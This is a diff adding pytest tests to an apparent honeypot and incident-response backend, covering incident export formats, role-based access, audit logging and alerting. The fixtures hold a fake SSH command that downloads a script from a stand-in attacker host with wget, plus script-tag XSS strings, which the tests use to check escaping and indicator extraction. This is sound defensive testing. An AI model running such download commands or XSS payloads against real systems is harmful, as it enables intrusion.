@@ -2,11 +2,13 @@
 
 from __future__ import annotations
 
+import asyncio
 import subprocess
 import sys
 from pathlib import Path
 from typing import Any
 
+import httpx
 import pytest
 from fastapi.testclient import TestClient
 from starlette.websockets import WebSocketDisconnect
@@ -15,6 +17,7 @@ PROJECT_ROOT = Path(__file__).resolve().parent.parent
 if str(PROJECT_ROOT) not in sys.path:
     sys.path.insert(0, str(PROJECT_ROOT))
 
+from backend import alerts
 from backend.auth import DEFAULT_INGEST_KEY
 from backend.containment import (
     get_active_rules,
@@ -613,4 +616,276 @@ def test_redis_probe_scoring_and_multi_protocol_correlation(
         for r in body["risk_breakdown"]
     )
     assert "internal cache service" in body["incident"]["owner_summary"]
+
+
+def test_exports_stix_blocklist_brief_xss_and_rbac(
+    api_client: TestClient,
+) -> None:
+    owner_headers = _login_headers(api_client, pin="1234")
+    analyst_headers = _login_headers(
+        api_client, username="analyst", password="hmg-analyst-2026"
+    )
+
+    # Create a high-risk incident containing untrusted <script> and external URL IOCs
+    api_client.post(
+        "/api/events",
+        headers=INGEST_HEADERS,
+        json={
+            "source_ip": "10.10.10.10",
+            "source_port": 52001,
+            "target_ip": "10.10.10.1",
+            "target_port": 8088,
+            "honeypot_service": "http_decoy",
+            "event_type": "http_sensitive_probe",
+            "details": {
+                "method": "GET",
+                "path": "/admin?<script>alert(1)</script>",
+                "user_agent": "curl/8.5.0",
+            },
+            "timestamp": "2026-12-20T11:00:00Z",
+        },
+    )
+    api_client.post(
+        "/api/events",
+        headers=INGEST_HEADERS,
+        json={
+            "source_ip": "10.10.10.10",
+            "source_port": 52002,
+            "target_ip": "10.10.10.1",
+            "target_port": 2222,
+            "honeypot_service": "ssh_decoy",
+            "event_type": "ssh_login_attempt",
+            "details": {"username": "root", "session_id": "s-exp"},
+            "timestamp": "2026-12-20T11:00:10Z",
+        },
+    )
+    last_resp = api_client.post(
+        "/api/events",
+        headers=INGEST_HEADERS,
+        json={
+            "source_ip": "10.10.10.10",
+            "source_port": 52002,
+            "target_ip": "10.10.10.1",
+            "target_port": 2222,
+            "honeypot_service": "ssh_decoy",
+            "event_type": "ssh_command",
+            "details": {
+                "username": "root",
+                "command": "wget http://evil.test/p.sh #<script>alert(2)</script>",
+                "session_id": "s-exp",
+            },
+            "timestamp": "2026-12-20T11:00:20Z",
+        },
+    )
+    inc_id = last_resp.json()["incident"]["id"]
+
+    # Error handling: bad format (400) and missing incident (404)
+    assert (
+        api_client.get(
+            f"/api/incidents/{inc_id}/export?format=xml", headers=analyst_headers
+        ).status_code
+        == 400
+    )
+    assert (
+        api_client.get(
+            "/api/incidents/9999/export?format=stix", headers=analyst_headers
+        ).status_code
+        == 404
+    )
+
+    # RBAC: owner blocked from stix/blocklist (403), allowed on brief (200)
+    assert (
+        api_client.get(
+            f"/api/incidents/{inc_id}/export?format=stix", headers=owner_headers
+        ).status_code
+        == 403
+    )
+    assert (
+        api_client.get(
+            f"/api/incidents/{inc_id}/export?format=blocklist", headers=owner_headers
+        ).status_code
+        == 403
+    )
+    brief_resp = api_client.get(
+        f"/api/incidents/{inc_id}/export?format=brief", headers=owner_headers
+    )
+    assert brief_resp.status_code == 200
+    assert "text/html" in brief_resp.headers["content-type"]
+    assert f'filename="hmg-incident-{inc_id}.html"' in brief_resp.headers[
+        "content-disposition"
+    ]
+    assert "<script>" not in brief_resp.text
+    assert "&lt;script&gt;alert(1)&lt;/script&gt;" in brief_resp.text
+    assert "&lt;script&gt;alert(2)&lt;/script&gt;" in brief_resp.text
+
+    # STIX 2.1 bundle validation
+    stix_resp = api_client.get(
+        f"/api/incidents/{inc_id}/export?format=stix", headers=analyst_headers
+    )
+    assert stix_resp.status_code == 200
+    assert "application/stix+json" in stix_resp.headers["content-type"]
+    assert f'filename="hmg-incident-{inc_id}.stix.json"' in stix_resp.headers[
+        "content-disposition"
+    ]
+    bundle = stix_resp.json()
+    assert bundle["type"] == "bundle"
+    assert bundle["spec_version"] == "2.1"
+    assert bundle["id"].startswith("bundle--")
+
+    objs = bundle["objects"]
+    types = {o["type"] for o in objs}
+    assert {"identity", "indicator", "attack-pattern", "note"}.issubset(types)
+    indicators = [o for o in objs if o["type"] == "indicator"]
+    assert any(
+        o["pattern"] == "[ipv4-addr:value = '10.10.10.10']" for o in indicators
+    )
+    assert any(
+        o["pattern"] == "[url:value = 'http://evil.test/p.sh']" for o in indicators
+    )
+    patterns = [o for o in objs if o["type"] == "attack-pattern"]
+    assert any(
+        ref["source_name"] == "mitre-attack" and ref["external_id"] == "T1110"
+        for ap in patterns
+        for ref in ap["external_references"]
+    )
+    assert any(
+        ref["source_name"] == "mitre-attack" and ref["external_id"] == "T1105"
+        for ap in patterns
+        for ref in ap["external_references"]
+    )
+
+    # Blocklist validation: excludes protected/gateway IPs
+    bl_resp = api_client.get(
+        f"/api/incidents/{inc_id}/export?format=blocklist", headers=analyst_headers
+    )
+    assert bl_resp.status_code == 200
+    assert "text/plain" in bl_resp.headers["content-type"]
+    assert f'filename="hmg-incident-{inc_id}.txt"' in bl_resp.headers[
+        "content-disposition"
+    ]
+    data_lines = [
+        line.strip()
+        for line in bl_resp.text.splitlines()
+        if line.strip() and not line.strip().startswith("#")
+    ]
+    assert "10.10.10.10" in data_lines
+    assert "http://evil.test/p.sh" in data_lines
+    assert "10.10.10.1" not in data_lines
+    assert "10.10.20.1" not in data_lines
+    assert "10.10.20.50" not in data_lines
+
+    # Audit log captures exports with actors and stays valid
+    audit_rows = api_client.get("/api/audit", headers=analyst_headers).json()
+    export_rows = [r for r in audit_rows if r["action"] == "incident_exported"]
+    assert len(export_rows) == 3
+    assert {r["actor"] for r in export_rows} == {"owner:clinic-staff", "analyst:analyst"}
+    assert api_client.get("/api/audit/verify", headers=analyst_headers).json()["valid"] is True
+
+
+def test_alerts_skip_noise_fire_on_medium_high_and_handle_errors(
+    api_client: TestClient,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    analyst_headers = _login_headers(
+        api_client, username="analyst", password="hmg-analyst-2026"
+    )
+
+    # Initially unconfigured -> booleans False
+    s_off = api_client.get("/api/settings", headers=analyst_headers).json()
+    assert s_off["alerts_configured"] == {"webhook": False, "telegram": False}
+
+    secret_webhook = "https://hooks.example.test/super-secret-path"
+    secret_tg_token = "123456:TOP_SECRET_TG_TOKEN"
+    secret_chat_id = "-100999999"
+    monkeypatch.setenv("HMG_WEBHOOK_URL", secret_webhook)
+    monkeypatch.setenv("HMG_TELEGRAM_BOT_TOKEN", secret_tg_token)
+    monkeypatch.setenv("HMG_TELEGRAM_CHAT_ID", secret_chat_id)
+
+    # Settings expose booleans ONLY, never leaking secrets/URLs
+    s_on = api_client.get("/api/settings", headers=analyst_headers)
+    assert s_on.status_code == 200
+    assert s_on.json()["alerts_configured"] == {"webhook": True, "telegram": True}
+    assert secret_webhook not in s_on.text
+    assert secret_tg_token not in s_on.text
+    assert secret_chat_id not in s_on.text
+
+    sent_posts: list[tuple[str, dict[str, Any]]] = []
+
+    class MockClient:
+        def __init__(self, *args: Any, **kwargs: Any) -> None:
+            pass
+
+        async def __aenter__(self) -> MockClient:
+            return self
+
+        async def __aexit__(self, *args: Any) -> None:
+            return None
+
+        async def post(self, url: str, json: dict[str, Any], **kwargs: Any) -> httpx.Response:
+            sent_posts.append((url, json))
+            return httpx.Response(status_code=200, json={"ok": True})
+
+    monkeypatch.setattr(alerts.httpx, "AsyncClient", MockClient)
+
+    noise_inc = {
+        "id": 1,
+        "source_ip": "10.10.10.10",
+        "risk_score": 25,
+        "risk_tier": "noise",
+        "status": "pending_approval",
+        "owner_summary": "Low risk",
+    }
+    med_inc = {
+        "id": 2,
+        "source_ip": "10.10.10.10",
+        "risk_score": 45,
+        "risk_tier": "medium",
+        "status": "pending_approval",
+        "owner_summary": "Medium risk",
+    }
+    high_inc = {
+        "id": 3,
+        "source_ip": "10.10.10.10",
+        "risk_score": 80,
+        "risk_tier": "high",
+        "status": "auto_quarantined",
+        "owner_summary": "High risk",
+    }
+
+    assert asyncio.run(alerts.send_incident_alert(noise_inc)) == {
+        "webhook": False,
+        "telegram": False,
+    }
+    assert sent_posts == []
+
+    assert asyncio.run(alerts.send_incident_alert(med_inc)) == {
+        "webhook": True,
+        "telegram": True,
+    }
+    assert asyncio.run(alerts.send_incident_alert(high_inc)) == {
+        "webhook": True,
+        "telegram": True,
+    }
+    assert len(sent_posts) == 4
+    assert sent_posts[0][0] == secret_webhook
+    assert f"bot{secret_tg_token}/sendMessage" in sent_posts[1][0]
+
+    # Timeout/network failure must never raise
+    class FailingClient:
+        def __init__(self, *args: Any, **kwargs: Any) -> None:
+            pass
+
+        async def __aenter__(self) -> FailingClient:
+            return self
+
+        async def __aexit__(self, *args: Any) -> None:
+            return None
+
+        async def post(self, url: str, json: dict[str, Any], **kwargs: Any) -> Any:
+            raise httpx.ReadTimeout("timed out")
+
+    monkeypatch.setattr(alerts.httpx, "AsyncClient", FailingClient)
+    res_fail = asyncio.run(alerts.send_incident_alert(high_inc))
+    assert res_fail == {"webhook": False, "telegram": False}
+
 
